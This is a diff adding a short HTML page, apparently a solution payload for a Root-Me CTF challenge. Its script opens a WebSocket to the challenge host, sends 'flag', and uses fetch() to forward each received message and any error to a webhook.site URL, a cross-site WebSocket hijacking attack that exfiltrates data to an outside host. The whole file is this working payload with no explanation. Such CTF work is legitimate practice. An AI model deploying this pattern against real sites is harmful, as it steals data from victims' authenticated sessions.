@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+  var ws = new WebSocket('ws://ctf08.root-me.org/ws');
+  
+  ws.onopen = function() {
+    ws.send('flag');
+  };
+  
+  ws.onmessage = function(msg) {
+    fetch('https://webhook.site/b219afc5-5f6b-4832-b82a-bd2e41763a70?data=' + encodeURIComponent(msg.data));
+  };
+
+  ws.onerror = function(e) {
+    fetch('https://webhook.site/b219afc5-5f6b-4832-b82a-bd2e41763a70?error=' + encodeURIComponent(JSON.stringify(e)));
+  };
+</script>
+</body>
+</html>
